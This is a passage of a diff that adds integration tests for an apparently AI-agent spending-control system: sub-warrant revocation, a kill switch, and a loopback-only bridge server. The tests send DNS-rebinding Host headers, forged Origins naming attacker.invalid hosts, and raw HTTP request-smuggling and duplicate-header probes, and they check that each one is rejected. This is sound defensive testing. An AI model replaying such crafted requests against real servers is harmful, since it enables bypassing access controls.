+          max_delegation_depth: 3,
+        },
+      }),
+    },
+  );
+  const mintD2 = await client.mintSubWarrant({
+    signedWarrant: JSON.parse(childSignedJson),
+    label: "Auditor-Depth2",
+  });
+  assert.equal(mintD2.ok, true);
+  assert.equal(state.warrants.length, 2);
+
+  // Unlock owner vault in ephemeral RAM and trigger 1-click cascading REVOKE on Depth 1
+  vault.unlock({ ownerKeyHex: setup.owner_sk_hex });
+  const revRes = await client.revokeSubWarrant(d1Warrant.warrant_id);
+  assert.equal(revRes.ok, true);
+  assert.equal(revRes.status, "REVOKED");
+  assert.equal(revRes.revoked_ids.length, 2);
+  assert.equal(revRes.reclaimed_to_root, "6000");
+  assert.equal(state.reserved, 0);
+  assert.equal(state.remaining, 20000);
+  assert.equal(state.warrants.every((w) => w.status === "REVOKED" && w.remaining === 0), true);
+
+  // (d) Authenticated Emergency Kill Switch drops root cap to 0 ($0.00) and blocks all spend
+  const ksRes = await client.triggerKillSwitch();
+  assert.equal(ksRes.ok, true);
+  assert.equal(ksRes.root_cap, 0);
+  assert.equal(ksRes.remaining, 0);
+  assert.equal(ksRes.kill_switch, true);
+  assert.equal(state.rootCap, 0);
+  assert.equal(state.killSwitch, true);
+
+  const postKillPay = await client.callMcpTool("valun_pay", {
+    domain: "127.0.0.1",
+    amount: "1",
+    request_id: "post-kill-1sat",
+  });
+  assert.equal(postKillPay.ok, false);
+  assert.equal(postKillPay.error_code, "E_KILL_SWITCH");
+  assert.equal(C.verifyDenialReceipt(postKillPay.denial_receipt, setup.root_pk_hex), true);
+
+  // Stale policy_seq replay is rejected with HTTP 409 E_ROLLBACK_REJECTED
+  await assert.rejects(
+    () =>
+      client.submitPolicyUpdate({
+        rootCap: 10000,
+        perTxCap: 5000,
+        dailyCap: 10000,
+        allowedDomains: ["127.0.0.1"],
+        killSwitch: false,
+        policySeq: ksRes.policy_seq, // stale!
+      }),
+    (err) => err.code === "E_ROLLBACK_REJECTED",
+  );
+});
+
+// ===========================================================================
+// 5. SWARM TELEMETRY 4-PANEL RENDERING & `cockpit_bridge.py` LOOPBACK GUARD
+// ===========================================================================
+
+test("S5. Swarm Telemetry (`valun demo swarm --json`) 4-panel rendering & cockpit_bridge.py Origin/Host loopback enforcement", async (t) => {
+  const C = await COCKPIT_MOD_PROMISE;
+
+  // 1. Generate a real offline ERC-8004 `#proof=v1z...` URL from valun_core and combine with exact valun_swarm_demo.py JSON schema
+  const swarmJsonStr = runReadonlyPython(`
+import json
+from valun_core import erc8004_accountability as E8
+
+built = E8.build_offline_erc8004_demo_bundle(agent_id=101, agent_name="valun-swarm-coder")
+art = built["artifacts"]
+swarm_out = {
+    "ok": True,
+    "elapsed_s": 13.84,
+    "passport": {
+        "envelope_magic": "VALUNPQ1",
+        "envelope_bytes": 2918,
+        "default_cap": 0,
+        "root_cap_sats": 20000,
+        "subwarrant_cap_sats": 5000,
+        "subwarrant_ttl_sec": 60,
+        "max_delegation_depth": 3,
+        "depth4_rejected": True,
+    },
+    "netting": {
+        "gross_sats": 9500,
+        "cancelled_sats": 9000,
+        "residual_sats": 500,
+        "compression_pct": 94.74,
+        "l1_txs": 0,
+        "gas_sats": 0,
+    },
+    "jailbreak": {
+        "attempted_sats": 50000,
+        "blocked": True,
+        "error_code": "E_CAP_EXCEEDED",
+        "leaked_sats": 0,
+        "denial_receipt_verified": True,
+    },
+    "bitcoin_spv": {
+        "bitcoind_version": "v28.1.0",
+        "network": "regtest",
+        "txid": "8b6e37e116c1c67f27a8d6989e623b0b7ca8895e09f72a78dc4b030af3297f41",
+        "amount_sats": 500,
+        "confirmations": 6,
+        "block_height": 108,
+        "merkle_depth": 1,
+        "verified": True,
+    },
+    "erc8004": {
+        "mode": "offline_fixture",
+        "evidence_hash": art.evidence_hash,
+        "proof_url": art.zero_rpc_proof_url,
+        "proof_url_len": len(art.zero_rpc_proof_url),
+        "node_verified": True,
+        "zero_rpc": True,
+        "validation_score": 100,
+        "verify_elapsed_ms": 15.6,
+    },
+}
+print(json.dumps(swarm_out))
+`);
+
+  const doc = new MiniDocument();
+  const state = C.ingestSwarmTelemetry(swarmJsonStr, C.createCockpitState(), 1800000100);
+  C.renderCockpitDom(doc, state);
+
+  // Verify Top Bar + all 4 Panels rendered accurately
+  assert.ok(doc.getElementById("pq-seal-badge").textContent.includes("VALUNPQ1"));
+  assert.ok(doc.getElementById("p1-root-cap").textContent.includes("20,000 sats"));
+  assert.equal(state.warrants.length, 3);
+  assert.ok(doc.getElementById("subwarrant-tree-root").textContent.includes("Coder"));
+  assert.ok(doc.getElementById("subwarrant-tree-root").textContent.includes("TTL:"));
+  assert.ok(doc.getElementById("subwarrant-tree-root").textContent.includes("Heartbeat Lease:"));
+  assert.ok(doc.getElementById("denial-stream-root").textContent.includes("E_CAP_EXCEEDED"));
+  assert.ok(doc.getElementById("denial-stream-root").textContent.includes("E_MAX_DEPTH"));
+  assert.equal(doc.getElementById("p4-compression-pct").textContent, "94.74%");
+  assert.ok(doc.getElementById("p4-spv-txid").textContent.includes("8b6e37e116c1c67f27a8d6989e623b0b7ca8895e09f72a78dc4b030af3297f41"));
+  assert.ok(doc.getElementById("p4-proof-url").textContent.includes("valun_proof_viewer.html#proof=v1z."));
+  assert.equal(doc.getElementById("btn-copy-proof-url").disabled, false);
+  assert.equal(doc.getElementById("btn-open-proof-viewer").disabled, false);
+
+  // 2. Verify `cockpit_bridge.py` rejects non-loopback bind (`0.0.0.0`) fail-closed
+  const badBind = cp.spawnSync(PYTHON_BIN, bridgeCliArgs(["--host", "0.0.0.0"]), {
+    cwd: os.tmpdir(),
+    encoding: "utf8",
+  });
+  assert.equal(badBind.status, 2);
+  assert.ok(badBind.stderr.includes("E_NON_LOOPBACK_HOST"));
+
+  // 3. Spawn `cockpit_bridge.py` on 127.0.0.1 with `--swarm-json` and verify Host / Origin / CSP guards
+  const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), "valun-cockpit-bridge-"));
+  const swarmFile = path.join(tmpDir, "swarm.json");
+  fs.writeFileSync(swarmFile, swarmJsonStr, "utf8");
+
+  let bridgeProc = null;
+  t.after(async () => {
+    if (bridgeProc) await bridgeProc.stop();
+    try {
+      fs.rmSync(tmpDir, { recursive: true, force: true });
+    } catch {}
+  });
+
+  bridgeProc = await spawnReadyJsonProcess(
+    PYTHON_BIN,
+    bridgeCliArgs(["--host", "127.0.0.1", "--port", "0", "--swarm-json", swarmFile]),
+  );
+  const bPort = bridgeProc.readyInfo.port;
+
+  // Legitimate loopback GET / returns HTML + strict CSP
+  const okHtml = await rawHttpRequest({ port: bPort, reqPath: "/" });
+  assert.equal(okHtml.status, 200);
+  assert.ok(String(okHtml.headers["content-security-policy"]).includes("default-src 'none'"));
+  assert.ok(okHtml.text.includes("VALUN · OWNER COCKPIT"));
+
+  // DNS-rebinding Host header -> 403 E_HOST_FORBIDDEN
+  const badHost = await rawHttpRequest({
+    port: bPort,
+    reqPath: "/cockpit/snapshot",
+    headers: { Host: "dns-rebind.attacker.invalid:8780" },
+  });
+  assert.equal(badHost.status, 403);
+  assert.equal(JSON.parse(badHost.text).error_code, "E_HOST_FORBIDDEN");
+
+  // Cross-origin CSRF & null Origin -> 403 E_ORIGIN_FORBIDDEN
+  const badOrigin = await rawHttpRequest({
+    port: bPort,
+    reqPath: "/cockpit/snapshot",
+    headers: { Origin: "https://evil.attacker.invalid" },
+  });
+  assert.equal(badOrigin.status, 403);
+  assert.equal(JSON.parse(badOrigin.text).error_code, "E_ORIGIN_FORBIDDEN");
+
+  const nullOrigin = await rawHttpRequest({
+    port: bPort,
+    reqPath: "/cockpit/snapshot",
+    headers: { Origin: "null" },
+  });
+  assert.equal(nullOrigin.status, 403);
+  assert.equal(JSON.parse(nullOrigin.text).error_code, "E_ORIGIN_FORBIDDEN");
+
+  // V120-07 strict HTTP/1.1 header enforcement on cockpit_bridge.py
+  const dupHost = await sendRawTcpHttp(
+    bPort,
+    `GET /cockpit/snapshot HTTP/1.1\r\nHost: 127.0.0.1:${bPort}\r\nHost: 127.0.0.1:${bPort}\r\nConnection: close\r\n\r\n`,
+  );
+  assert.equal(dupHost.status, 400);
+  assert.equal(JSON.parse(dupHost.body).error_code, "E_INVALID_REQUEST");
+
+  const dupSig = await sendRawTcpHttp(
+    bPort,
+    `GET /cockpit/snapshot HTTP/1.1\r\nHost: 127.0.0.1:${bPort}\r\nX-Valun-Owner-Signature: aa\r\nX-Valun-Owner-Signature: bb\r\nConnection: close\r\n\r\n`,
+  );
+  assert.equal(dupSig.status, 400);
+  assert.equal(JSON.parse(dupSig.body).error_code, "E_INVALID_REQUEST");
+
+  const missingHost = await sendRawTcpHttp(
+    bPort,
+    `GET /cockpit/snapshot HTTP/1.1\r\nConnection: close\r\n\r\n`,
+  );
+  assert.equal(missingHost.status, 400);
+  assert.equal(JSON.parse(missingHost.body).error_code, "E_INVALID_REQUEST");
+
+  const chunkedPost = await sendRawTcpHttp(
+    bPort,
+    `POST /mcp HTTP/1.1\r\nHost: 127.0.0.1:${bPort}\r\nTransfer-Encoding: chunked\r\nConnection: close\r\n\r\n0\r\n\r\n`,
+  );
+  assert.equal(chunkedPost.status, 400);
+  assert.equal(JSON.parse(chunkedPost.body).error_code, "E_INVALID_REQUEST");
+
+  // ValunCockpitClient connects directly to cockpit_bridge.py and auto-hydrates /cockpit/snapshot
+  const bridgeClient = new C.ValunCockpitClient({ proxyUrl: `http://127.0.0.1:${bPort}` });
+  await bridgeClient.fetchHealth();
+  assert.equal(bridgeClient.state.bridgeDetected, true);
+  assert.equal(bridgeClient.state.netting.compressionPct, 94.74);
+  assert.equal(bridgeClient.state.warrants.length, 3);
+});
+
+// ===========================================================================
+// 6. STDLIB-ONLY BRIDGE AUDIT, `admin_token` AUTH & MANAGED SQLITE WAL BRIDGE
+// ===========================================================================
+
+test("S6. cockpit_bridge.py pure-stdlib AST audit, admin_token /admin/policy enforcement, and Depth-3 SQLite WAL bridge hydration", async (t) => {
+  const C = await COCKPIT_MOD_PROMISE;
+
+  // 1. Verify cockpit_bridge.py uses only Python 3.12+ stdlib + internal valun_core/enclave (zero external deps)
+  const astCheck = runReadonlyPython(
+    `
+import ast, json, os, sys
+from pathlib import Path
+
+src = Path(os.environ["BRIDGE_PATH"]).read_text(encoding="utf-8")
+tree = ast.parse(src)
+allowed = set(sys.stdlib_module_names) | {"valun_core", "enclave"}
+non_stdlib = []
+for node in ast.walk(tree):
+    if isinstance(node, ast.Import):
+        for alias in node.names:
+            top = alias.name.split(".")[0]
+            if top not in allowed:
+                non_stdlib.append(top)
+    elif isinstance(node, ast.ImportFrom) and node.level == 0 and node.module:
+        top = node.module.split(".")[0]
+        if top not in allowed:
+            non_stdlib.append(top)
+print(json.dumps({"non_stdlib": non_stdlib}))
+`,
+    { BRIDGE_PATH: BRIDGE_PY_PATH },
+  );
+  assert.deepEqual(JSON.parse(astCheck).non_stdlib, []);
+
+  // 2. Provision a passport with Depth 1 -> Depth 2 -> Depth 3 sub-warrants and an admin_token file
+  const tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), "valun-cockpit-managed-"));
+  let bridgeProc = null;
+  t.after(async () => {
+    if (bridgeProc) await bridgeProc.stop();
+    try {
+      fs.rmSync(tmpDir, { recursive: true, force: true });
+    } catch {}
+  });
+
+  const adminTokenSecret = "valun-ephemeral-admin-token-99887766";
+  const prepJson = runReadonlyPython(
+    `
+import json, os, secrets
+from pathlib import Path
+from valun_core import delegation as D, passport as P, runtime_proxy as RP
+from valun_core.pq_hybrid_envelope import generate_hybrid_keypair
+from valun_core.schnorr import KeyPair
+
+work = Path(os.environ["MANAGED_TMP"])
+owner_kp = KeyPair.from_seed(b"managed-bridge-owner")
+root_kp = KeyPair.from_seed(b"managed-bridge-root")
+d1_kp = KeyPair.from_seed(b"managed-bridge-d1")
+d2_kp = KeyPair.from_seed(b"managed-bridge-d2")
+d3_kp = KeyPair.from_seed(b"managed-bridge-d3")
+
+seal_seed = secrets.token_bytes(96)
+seal_kp = generate_hybrid_keypair(seed96=seal_seed)
+seal_file = work / "seal.key"
+seal_file.write_text(seal_seed.hex() + "\\n", encoding="ascii")
+
+tok_file = work / "admin.token"
+tok_file.write_text(os.environ["ADMIN_TOK"] + "\\n", encoding="utf-8")
+
+pp = P.create_passport(owner_kp, root_agent_key=root_kp, unit="USD_CENTS")
+pol = P.OwnerPolicy.sign_new(
+    owner_kp,
+    passport_id=pp.passport_id,
+    root_agent_pubkey=root_kp.pubkey.hex(),
+    policy_seq=1,
+    unit="USD_CENTS",
+    root_cap=20000,
+    per_tx_cap=5000,
+    daily_cap=20000,
+    allowed_domains=["127.0.0.1", "localhost"],
+    allowed_schemes=["https"],
+    max_delegation_depth=3,
+)
+P.apply_owner_policy(pp, pol)
+pp_file = work / "managed.valun"
+db_file = work / "managed.sqlite"
+P.export_passport_file(pp, pp_file, seal_kp)
+
+with RP.PassportRuntime.open_sealed(pp_file, seal_kp, db_file) as rt:
+    m1 = rt.call_tool("valun_delegate_budget", {
+        "op": "mint", "request_id": "m1", "delegate_pubkey": d1_kp.pubkey.hex(),
+        "cap": "5000", "ttl_sec": 60, "domains": ["127.0.0.1", "localhost"],
+    })
+    sw1 = D.SubWarrant.from_dict(m1["warrant"], verify=True)
+    sw2 = D.mint_subwarrant(issuer_signer=d1_kp, policy=pol, delegate_pubkey=d2_kp.pubkey.hex(), cap=2000, ttl_sec=55, domains=["127.0.0.1"], parent=sw1, parent_remaining=5000)
+    rt.call_tool("valun_delegate_budget", {"op": "mint", "request_id": "m2", "signed_warrant": sw2.to_dict()})
+    sw3 = D.mint_subwarrant(issuer_signer=d2_kp, policy=pol, delegate_pubkey=d3_kp.pubkey.hex(), cap=500, ttl_sec=50, domains=["127.0.0.1"], parent=sw2, parent_remaining=2000)
+    rt.call_tool("valun_delegate_budget", {"op": "mint", "request_id": "m3", "signed_warrant": sw3.to_dict()})
+    rt.export_sealed(pp_file)
+
+kill_pol = P.OwnerPolicy.sign_new(
+    owner_kp,
+    passport_id=pp.passport_id,
+    root_agent_pubkey=root_kp.pubkey.hex(),
+    policy_seq=2,
+    unit="USD_CENTS",
+    root_cap=0,
+    per_tx_cap=0,
+    daily_cap=0,
+    allowed_domains=[],
+    allowed_schemes=["https"],
+    kill_switch=True,
+    max_delegation_depth=0,
+).to_dict()
+
+print(json.dumps({
+    "passport_path": str(pp_file),
+    "seal_key_path": str(seal_file),
+    "state_db_path": str(db_file),
+    "token_path": str(tok_file),
+    "kill_pol": kill_pol,
+}))
+`,
+    { MANAGED_TMP: tmpDir, ADMIN_TOK: adminTokenSecret },
+  );
+  const prep = JSON.parse(prepJson);
+
+  bridgeProc = await spawnReadyJsonProcess(
+    PYTHON_BIN,
+    bridgeCliArgs([
+      "--host",
+      "127.0.0.1",
+      "--port",
+      "0",
+      "--passport",
+      prep.passport_path,
+      "--seal-key",
+      prep.seal_key_path,
+      "--state-db",
+      prep.state_db_path,
+      "--repo-root",
+      VALUN_REPO_ROOT,
+      "--admin-token-file",
+      prep.token_path,
+    ]),
+  );
+
+  const vault = C.createEphemeralOwnerVault();
+  const state = C.createCockpitState();
+  const client = new C.ValunCockpitClient({
+    proxyUrl: bridgeProc.readyInfo.cockpit_url,
+    vault,
+    state,
+  });
+
+  await client.fetchHealth();
+  assert.equal(state.unit, "USD_CENTS");
+  assert.equal(state.rootCap, 20000);
+  assert.equal(state.warrants.length, 3);
+  assert.deepEqual(
+    state.warrants.map((w) => w.depth),
+    [1, 2, 3],
+    "Expected Depth 1 -> Depth 2 -> Depth 3 sub-warrant chain hydrated from SQLite WAL",
+  );
+
+  // Wrong admin_token fails closed with HTTP 403 E_ADMIN_AUTH_REQUIRED
+  vault.unlock({ adminToken: "wrong-admin-token-0000000000" });
+  await assert.rejects(
+    () =>
+      client.submitPolicyUpdate({
+        rootCap: 0,
+        perTxCap: 0,
+        dailyCap: 0,
+        killSwitch: true,
+        preSignedPolicy: prep.kill_pol,
+      }),
+    (err) => err.code === "E_ADMIN_AUTH_REQUIRED",
+  );
+
+  // Valid admin_token in ephemeral RAM authorizes pre-signed $0 Kill Switch through cockpit_bridge -> valun-proxy!
+  vault.unlock({ adminToken: adminTokenSecret });
+  const ks = await client.submitPolicyUpdate({
+    rootCap: 0,
+    perTxCap: 0,
+    dailyCap: 0,
+    killSwitch: true,
+    preSignedPolicy: prep.kill_pol,
+  });
+  assert.equal(ks.ok, true);
+  assert.equal(ks.root_cap, 0);
+  assert.equal(ks.kill_switch, true);
+  assert.equal(C.formatUnitAmount(state.rootCap, "USD_CENTS"), "$0.00");
+
+  // H-05 write-through: the sealed .valun file on disk immediately reflects policy_seq=2 kill_switch=True
+  const sealedAfter = JSON.parse(
+    runReadonlyPython(
+      `
+import json, os
+from valun_core import passport as P
+seal_kp = P.load_seal_key(os.environ["SEAL_KEY"])
+pp = P.import_passport_file(os.environ["PP_FILE"], seal_kp)
+print(json.dumps({"policy_seq": pp.policy.policy_seq, "kill_switch": pp.policy.kill_switch, "root_cap": pp.policy.root_cap}))
+`,
+      { SEAL_KEY: prep.seal_key_path, PP_FILE: prep.passport_path },
+    ),
+  );
+  assert.equal(sealedAfter.policy_seq, 2);
+  assert.equal(sealedAfter.kill_switch, true);
+  assert.equal(sealedAfter.root_cap, 0);
+
+  // M-01 / V120-08: live snapshot refresh sees kill_switch=True and warrant heartbeat leases
+  const snapAfter = await client.fetchBridgeSnapshot();
+  assert.equal(snapAfter.policy.kill_switch, true);
+  assert.equal(snapAfter.state.warrants.every((w) => Number(w.heartbeat_lease_sec) > 0), true);
+});
